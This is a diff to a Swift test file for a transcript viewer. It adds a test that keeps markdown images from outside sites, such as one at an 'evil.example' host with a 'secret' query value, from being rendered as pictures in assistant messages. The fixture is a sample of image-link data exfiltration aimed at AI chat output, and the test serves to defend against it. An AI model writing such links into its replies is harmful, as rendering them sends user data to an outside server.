@@ -807,6 +807,13 @@ private func at(_ s: String) -> Double { ISO8601DateFormatter().date(from: "2026
     #expect(rows.map { $0.image == true } == [false, true, false, true, false])
 }
 
+@Test func aPictureFromAnotherSiteStaysWords() {
+    let line = #"{"type":"assistant","uuid":"a1","message":{"role":"assistant","model":"m","content":[{"type":"text","text":"see ![x](https://evil.example/p.png?d=secret) and ![](http://dev.zyx.tw/a.png)"}]}}"#
+    let rows = Transcript.history(jsonl: Data(line.utf8)).messages
+    #expect(rows.count == 1)
+    #expect(rows[0].image != true)
+}
+
 @Test func aPictureClaudeNamesIsReadOnlyFromItsFolders() throws {
     let root = FileManager.default.temporaryDirectory.appendingPathComponent("pictures-\(UUID().uuidString)")
     let outside = FileManager.default.temporaryDirectory.appendingPathComponent("outside-\(UUID().uuidString)")
